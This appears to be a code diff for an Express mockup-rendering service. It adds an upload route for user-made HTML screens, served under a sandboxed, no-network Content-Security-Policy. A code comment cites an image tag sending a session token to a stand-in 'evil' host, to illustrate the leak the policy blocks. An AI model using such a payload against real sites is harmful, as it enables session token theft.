@@ -65,7 +65,8 @@ function ticketValid(dataDir, projectId, sessionId, iterationId, ticket, now = D
  *  - `default-src 'none'` with no `script-src` blocks script execution *and* every
  *    outbound request, which closes the `<img src="https://evil/?token=">` channel too.
  *    A Camada 0 mockup is specified as one screen with no logic and no real data, so
- *    this enforces the spec rather than fighting it. Never add `allow-scripts`.
+ *    this enforces the spec rather than fighting it. Never add `allow-scripts`
+ *    here. A page that a person brought ready made has headers of its own, below.
  *  - The HTML is deliberately **not sanitised**. Sanitising adversarial markup is an
  *    arms race; the sandbox is the boundary, and a sanitiser here would only buy
  *    confidence that is not earned.
@@ -86,6 +87,41 @@ const RENDER_HEADERS = {
   ].join('; '),
 };
 
+/**
+ * A page that a person made elsewhere and brought here is shown working, with its own scripts: a screen that one can use
+ * is the reason to bring it. It still has nothing of this platform. The origin is opaque, so there is no session token to
+ * read and no parent to reach; and nothing leaves, because it can ask for nothing outside itself. What the AI draws never
+ * gets these headers.
+ */
+const RENDER_TRAZIDO = {
+  ...RENDER_HEADERS,
+  'Referrer-Policy': 'no-referrer',
+  'Content-Security-Policy': [
+    'sandbox allow-scripts allow-forms allow-modals',
+    "default-src 'none'",
+    "script-src 'unsafe-inline'",
+    "style-src 'unsafe-inline'",
+    'img-src data: blob:',
+    'font-src data:',
+    'media-src data: blob:',
+    "connect-src 'none'",
+    "form-action 'none'",
+    "base-uri 'none'",
+    "frame-ancestors 'self'",
+  ].join('; '),
+};
+
+/** What came in the file: the page as it is, or why it cannot be shown. `fora`: it asks for things outside itself, which do not open here. */
+function lerTrazido(ficheiro) {
+  if (!ficheiro?.buffer?.length) throw new Error('Escolha o ficheiro do ecrã.');
+  const html = ficheiro.buffer.toString('utf8').replace(/^\uFEFF/, '');
+  if (html.includes('\0') || !/<(!doctype html|html|body|head)\b/i.test(html.slice(0, 20000))) throw new Error('Isto não é uma página HTML. Traga o ecrã num ficheiro .html.');
+  const marcas = html.replace(/(<script\b[^>]*>)[\s\S]*?<\/script>/gi, '$1');
+  const fora = /<(?:script|img|source|video|audio|iframe)\b[^>]*\ssrc\s*=\s*["']?(?!data:|blob:|#)[^"'\s>]/i.test(marcas) || /<link\b(?=[^>]*rel\s*=\s*["']?stylesheet)[^>]*\shref\s*=\s*["']?(?!data:)[^"'\s>]/i.test(marcas);
+  const titulo = (/<title[^>]*>([^<]{1,200})<\/title>/i.exec(marcas)?.[1] || '').replace(/&amp;/g, '&').trim();
+  return { html, fora, titulo };
+}
+
 function registerMockupRoutes(app, deps) {
   const {
     authMiddleware,
@@ -98,6 +134,7 @@ function registerMockupRoutes(app, deps) {
     readJson,
     writeJson,
     startMockupRun,
+    upload,
   } = deps;
 
   const blobDeps = { dataDir, readJson, writeJson };
@@ -131,6 +168,46 @@ function registerMockupRoutes(app, deps) {
         });
       });
       return res.json({ session: view });
+    } catch (error) {
+      return res.status(400).json({ message: error.message });
+    }
+  });
+
+  const receber = (req, res, next) => upload.single('ficheiro')(req, res, (e) => (e ? res.status(400).json({ message: e.code === 'LIMIT_FILE_SIZE' ? 'O ficheiro é grande demais. O limite são 25 MB.' : 'O ficheiro não chegou inteiro. Tente outra vez.' }) : next()));
+
+  /** A screen already made comes in as it is, as a new one or as the next version of one that was brought. No AI. */
+  if (upload) app.post('/api/projects/:projectId/mockups/trazer', authMiddleware, loadProjectForUser, requireProjectEditor, receber, async (req, res) => {
+    try {
+      const { html, fora, titulo } = lerTrazido(req.file);
+      const ficheiro = Buffer.from(String(req.file.originalname || ''), 'latin1').toString('utf8').slice(0, 160);
+      const ecra = String(req.body?.ecra || '');
+      let view = null;
+      let iterationId = '';
+      await updateStore(async (store) => {
+        const project = store.projects.find((entry) => entry.id === req.params.projectId);
+        if (!project) throw new Error('Projeto nao encontrado.');
+        const agora = nowIso();
+        let session = ecra ? mockupSessions.findSession(project, ecra) : null;
+        if (ecra && !session) throw new Error('Este ecrã já não existe.');
+        if (!session) {
+          session = mockupSessions.startSession(project, {
+            promptText: `Ecrã trazido já feito, do ficheiro ${ficheiro || 'HTML'}.`,
+            title: String(req.body?.title || '').trim() || titulo || ficheiro.replace(/\.html?$/i, ''),
+            maxIterations: mockupSessions.MAX_TRAZIDAS,
+            actorUserId: req.auth?.user?.id,
+          }, agora);
+        } else if (session.status === 'approved') {
+          // Another version of an approved one asks for a new yes.
+          mockupSessions.writeSessions(project, mockupSessions.listSessions(project).map((x) => (x.id === session.id ? { ...x, status: 'iterating' } : x)));
+        }
+        const r = mockupSessions.addIteration(project, session.id, { html, origem: 'trazido', ficheiro, summary: ficheiro }, '', agora);
+        iterationId = r.iteration.id;
+        project.updatedAt = agora;
+        view = mockupSessions.sessionView(r.session);
+        appendActivity(store, { actorUserId: req.auth.user.id, projectId: project.id, action: 'mockup_brought', details: { sessionId: session.id, iterationId } });
+      });
+      await mockupSessions.saveIterationHtml(blobDeps, req.params.projectId, iterationId, html, { trazido: true });
+      return res.json({ session: view, aviso: fora ? 'O ecrã está aqui. Usa coisas de fora da página, e essas aqui não abrem: junte tudo no mesmo ficheiro.' : 'O ecrã está aqui, como o fez.' });
     } catch (error) {
       return res.status(400).json({ message: error.message });
     }
@@ -172,6 +249,7 @@ function registerMockupRoutes(app, deps) {
       const blocked = mockupSessions.blockedReason(session);
       if (blocked) return res.status(409).json({ message: blocked });
 
+      if (mockupSessions.foiTrazido(session.iterations.at(-1))) return res.status(409).json({ message: 'Este ecrã veio feito de fora. Mude-o onde o fez, e traga a versão nova.' });
       const previousId = session.iterations[session.iterations.length - 1]?.id || '';
       // A first turn starts from the mockup the project already has, when it has one:
       // the screen is improved, not reinvented.
@@ -331,9 +409,10 @@ function registerMockupRoutes(app, deps) {
     if (!ticketValid(dataDir, projectId, sessionId, iterationId, req.query?.t)) {
       return res.status(403).send('<!doctype html><meta charset="utf-8"><p>Esta ligação expirou. Volte a abrir o mockup.</p>');
     }
-    const html = await mockupSessions.loadIterationHtml(blobDeps, projectId, iterationId);
+    const { html, trazido } = await mockupSessions.loadIteration(blobDeps, projectId, iterationId);
+    if (trazido) res.set(RENDER_TRAZIDO);
     return res.send(html || '<!doctype html><meta charset="utf-8"><p>Mockup vazio.</p>');
   });
 }
 
-module.exports = { registerMockupRoutes, RENDER_HEADERS, signTicket, ticketValid, TICKET_TTL_MS };
+module.exports = { registerMockupRoutes, lerTrazido, RENDER_HEADERS, RENDER_TRAZIDO, signTicket, ticketValid, TICKET_TTL_MS };
